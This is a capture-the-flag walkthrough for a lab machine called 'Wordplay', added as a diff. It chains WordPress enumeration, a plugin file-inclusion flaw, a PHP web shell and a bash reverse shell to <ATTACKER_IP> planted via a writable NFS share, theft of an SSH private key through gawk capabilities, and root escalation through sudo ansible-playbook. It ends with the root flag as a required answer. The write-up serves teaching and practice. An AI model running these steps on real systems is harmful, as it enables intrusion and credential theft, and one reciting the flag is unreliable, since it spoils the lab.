@@ -1,0 +1,92 @@
+Wordplay (HackSmarter Labs) — Walkthrough
+=========================================
+
+Target: 10.0.18.156 (lklinux1.local)
+Category: Linux CTF (Medium)
+Author: Sharat S Unnithan
+Date: 2026-12-22 UTC
+Root flag: 507e9603008398a10fbf4474dd769d5a
+
+1. Recon
+--------
+$ nmap -Pn -n -p- --open -sV --version-light 10.0.18.156
+Open ports: 22 (OpenSSH 10.2p1), 80 (Apache 2.4.66 / WordPress 6.9.4),
+111 (rpcbind), 2049 (NFS).
+
+$ sudo sh -c 'echo "10.0.18.156 lklinux1.local" >> /etc/hosts'
+
+2. WordPress enumeration
+------------------------
+$ wpscan --url http://lklinux1.local --enumerate u
+Users found: admin, john
+
+Weak credentials: john:john (authenticated, non-administrator).
+
+$ wpscan --url http://lklinux1.local --enumerate ap --plugins-detection aggressive
+Plugin: post-slides 1.0.1 — Local File Inclusion (CVE-2025-15491)
+The `[post-slides skin="..."]` shortcode includes the supplied path
+with `.php` appended and no traversal validation.
+
+3. NFS share
+------------
+$ showmount -e 10.0.18.156
+/var/nfs/documents *
+
+$ sudo mkdir -p /tmp/wordplay-nfs
+$ sudo mount -t nfs 10.0.18.156:/var/nfs/documents /tmp/wordplay-nfs
+$ ls -la /tmp/wordplay-nfs
+drwxrwxrwx 2 nobody nogroup 4096 .   # world-writable
+Employee Handbook.pdf, Internal News.pdf
+
+4. LFI + NFS shell
+------------------
+$ echo '<?php system("/bin/bash /var/nfs/documents/bash.sh");?>' > /tmp/wordplay-nfs/shell.php
+$ cat > /tmp/wordplay-nfs/bash.sh << 'EOF'
+#!/bin/bash
+/bin/bash -i >& /dev/tcp/<ATTACKER_IP>/443 0>&1
+EOF
+$ chmod +x /tmp/wordplay-nfs/bash.sh
+
+Create a WordPress page with shortcode block:
+[post-slides skin="../../../../var/nfs/documents/shell"]
+
+$ nc -nlvp 443
+Connect from 10.0.18.156; www-data@lklinux1 shell obtained.
+(Reverse-shell listener IP redacted in published material.)
+
+5. Capabilities + SSH key
+-------------------------
+$ getcap -r / 2>/dev/null
+/usr/bin/gawk cap_dac_read_search=ep
+
+$ gawk 'BEGIN{while((getline l < "/home/martin/.ssh/id_rsa")>0) print l}' > martin_key
+$ chmod 600 martin_key
+$ ssh martin@10.0.18.156 -i martin_key
+uid=1000(martin) gid=1000(martin) groups=1000(martin)
+
+6. Privilege escalation
+-----------------------
+$ sudo -l
+User martin may run the following commands on lklinux1:
+    (root) NOPASSWD: /usr/bin/ansible-playbook
+
+$ cat > /tmp/read_flag.yml << 'EOF'
+- hosts: localhost
+  tasks:
+    - name: Read Proof
+      ansible.builtin.shell: cat /root/root.txt
+      register: flag
+    - debug:
+        var: flag.stdout_lines
+EOF
+$ sudo /usr/bin/ansible-playbook /tmp/read_flag.yml
+"flag.stdout_lines": ["507e9603008398a10fbf4474dd769d5a"]
+
+7. Cleanup
+----------
+Remove shell.php/bash.sh from the NFS share, unmount it, remove local
+scratch files and the captured key. No persistent access left behind.
+
+Required answer
+---------------
+Root flag: 507e9603008398a10fbf4474dd769d5a
